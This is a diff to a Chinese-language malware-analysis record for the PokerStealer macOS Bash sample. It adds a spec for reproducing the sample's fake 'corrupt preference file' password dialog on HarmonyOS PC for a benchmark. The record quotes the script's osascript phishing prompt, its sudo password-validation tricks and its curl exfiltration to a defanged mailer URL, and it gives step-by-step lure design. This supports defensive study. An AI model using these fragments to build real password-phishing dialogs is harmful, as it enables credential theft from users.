@@ -25,6 +25,8 @@ analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_REWRITE_EVIDENCE
 audit_date: 2026-12-07
+behavior_5class: "行为1A·原生/脚本假密码框"
+harmony_demo_mapping: "对应鸿蒙 PC「黑1A ArkUI 假系统密码框」：用 ArkUI CustomDialog 1:1 复刻 macOS System Events 原生 dialog——顶部锁形图标 + 标题「Password」；正文「检测到偏好设置文件损坏，必须修复」，并代入当前用户名；TextInput 设为 InputType.Password（隐藏回显），仅一个 OK 按钮；点击后进入本地模拟「口令校验」状态机：失败弹第二层 dialog「Incorrect password. Click Ok to try again.」并返回输入框循环（对应脚本的递归重试），成功则进入模拟的 root 提权分支并展示「修复完成」；后续窃密/外传由 mock HTTP 服务承接，不接触真实凭据。"
 ---
 # [sample] PokerStealer_CorruptPrefDialog_2cbb404c（3.3KB Bash脚本谎称偏好设置文件损坏弹osascript假密码框+sudo提权外传）
 
@@ -87,3 +89,29 @@ audit_date: 2026-12-07
 - 原报告静态命中含 `sudo_stdin_privesc` 与 `remote_stage_fetch`，ground_truth 仅见 `sudo launchctl/defaults` 与 curl 外传，未见 `sudo -S` 读 stdin 或远程阶段下载的直接字节。
 - 原报告称口令被回传 mail.php，ground_truth 仅见 curl 以 `${the_message}` 等变量 POST 至 hxxp://psidude[.]com/mailer/mail[.]php，未见邮件正文拼接口令的直接字节；归档哈希 `6947750b...` 亦不在 ground_truth 中，无法复核。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`行为1A·原生/脚本假密码框`
+- **方案 A 归属赛道**：`密码框诱导`（细分类型：`ui_fake_password_modal`）
+- **对应鸿蒙 PC 模拟目标**：对应鸿蒙 PC「黑1A ArkUI 假系统密码框」：用 ArkUI CustomDialog 1:1 复刻 macOS System Events 原生 dialog——顶部锁形图标 + 标题「Password」；正文「检测到偏好设置文件损坏，必须修复」，并代入当前用户名；TextInput 设为 InputType.Password（隐藏回显），仅一个 OK 按钮；点击后进入本地模拟「口令校验」状态机：失败弹第二层 dialog「Incorrect password. Click Ok to try again.」并返回输入框循环（对应脚本的递归重试），成功则进入模拟的 root 提权分支并展示「修复完成」；后续窃密/外传由 mock HTTP 服务承接，不接触真实凭据。
+- **界面诱骗规格（UI 复现要素）**：【窗口载体】由 osascript 调起 macOS 原生 System Events 对话框（非 WebView/Flutter 自绘）[实测字节]。【标题】'Password'；【图标】with icon ${the_icon}（脚本变量传入，本次节选未给出具体图标资源名）[实测字节]。【正文逐字】'A corrupt preference file has been detected and must be repaired.' + ' Enter the password for the user account ${the_username} to continue:'——${the_username} 代入本机用户名，使“系统在修复我的偏好设置”更可信 [实测字节]。【输入控件】default answer "" with hidden answer（密码掩码）[实测字节]。【按钮】{OK}，default button OK [实测字节]。【失败反馈逐字】'Incorrect password. Click Ok to try again.' buttons {OK} default button OK，随后无限递归回弹 [实测字节]。【同族参考】模仿系统偏好/配置修复的冷启动惊吓话术，与该家族（PokerStealer/ModStealer 群）其它脚本形态一致，可参考其措辞但勿作为本样本字节直出。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口)：约 3.3KB 的明文 Bash 脚本（本样本自 zip 包解出，属 ObjectiveSee 档案的 PokerStealer 变种，与 ModStealer 及盗版激活器同源分发），由用户手动执行或经激活器 wrapper 调起。
+- Step 2 (身份伪装/绕过)：脚本冒充系统维护程序——用 'tell application \"System Events\"' + 'activate' 把真正的系统事件对话框拉到前台，谎称「A corrupt preference file has been detected and must be repaired.」，并把提示语个性化到本机用户名 ${the_username}，诱导用户相信这是系统在修复其偏好设置。
+- Step 3 (诱骗界面与交互)：request_password() 通过 osascript -l AppleScript ... display dialog ... with title \"Password\" default answer \"\" with hidden answer buttons {\"OK\"} 弹出密码框；test_password() 先 sudo -k 清空凭据缓存，再用 do shell script \"id -u\" user name ... password ... with administrator privileges 验证；密码错误则 display dialog \"Incorrect password. Click Ok to try again.\" 并递归回到 request_password() 无限重试。
+- Step 4 (关键系统 API/命令调用)：osascript -l AppleScript（System Events display dialog、do shell script ... with administrator privileges）；sudo -k；test_sudo() 中 echo \"${the_password}\" | sudo -S touch .saywhat 2>/dev/null & 后台执行，sleep 2 后用 stat -xt \"%H%M\" .saywhat | grep Access | cut -d ' ' -f 2 比对访问时间，判断 sudo 口令是否有效，规避对 TTY 交互的依赖。
+- Step 5 (窃密/持久化/外传)：校验通过后置 root_access=\"true\" 并 return 0；其后（本样本节选之外、档案与同族补全）将 root 权限用于重新启用 ssh/launchd 持久化、读取 1Password 钥匙串及系统凭据，并经 php mailer 外传——该尾部实现未在本次 deep_gt 字节节选内展开，标为 [同族动态行为参考]。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- text_preview 明文 Bash：function request_password() 中 osascript -l AppleScript -e "tell application \"System Events\"" -e "activate" -e "display dialog \"${blahblah}\" with icon ${the_icon} with title \"Password\" default answer \"\" with hidden answer buttons {\"OK\"} default button \"OK\"
+- text_preview 明文 Bash：local blahblah="A corrupt preference file has been detected and must be repaired[.]" 与 "${blahblah} Enter the password for the user account ${the_username} to continue:"（话说加个性化用户名）
+- text_preview 明文 Bash：function test_password() 中 sudo -k，随后 osascript -l AppleScript -e "do shell script \"id -u\" user name \"${the_username}\" password \"${the_password}\" with administrator privileges"，并在 [ "${the_uid}" == "0" ] 为真时置 root_access="true"
+- text_preview 明文 Bash：function test_sudo() 中 echo "${the_password}" | sudo -S touch [.]saywhat 2>/dev/null & 配合 sleep 2 与 stat -xt "%H%M" [.]saywhat | grep Access | cut -d ' ' -f 2 的访问时间戳比对逻辑（判定 sudo 口令有效）
+
+> **静态 vs 动态边界诚实声明**：本样本为明文 Bash 脚本（deep_gt 中 macho/dmg/xar_pkg 均为 null、decrypted 为空），弹窗文案、System Events 调用与 sudo 校验均来自 text_preview 直接明文，属逐字节实证；但 text_preview 在 test_sudo() 时间戳比对处被截断，密码成功后的凭据读取、ssh/launchd 重启用与 php mailer 外传等尾部逻辑无法从本次节选字节直读，按同族档案（page-tagger OS-109，source=page_tagger_os_156，family=PokerStealer (CorPref)，pt_dossier 的 archive_name 字段在输入中截断未引用）标注为 [同族动态行为参考]。
+<!-- HARMONYOS_REPRO_END -->
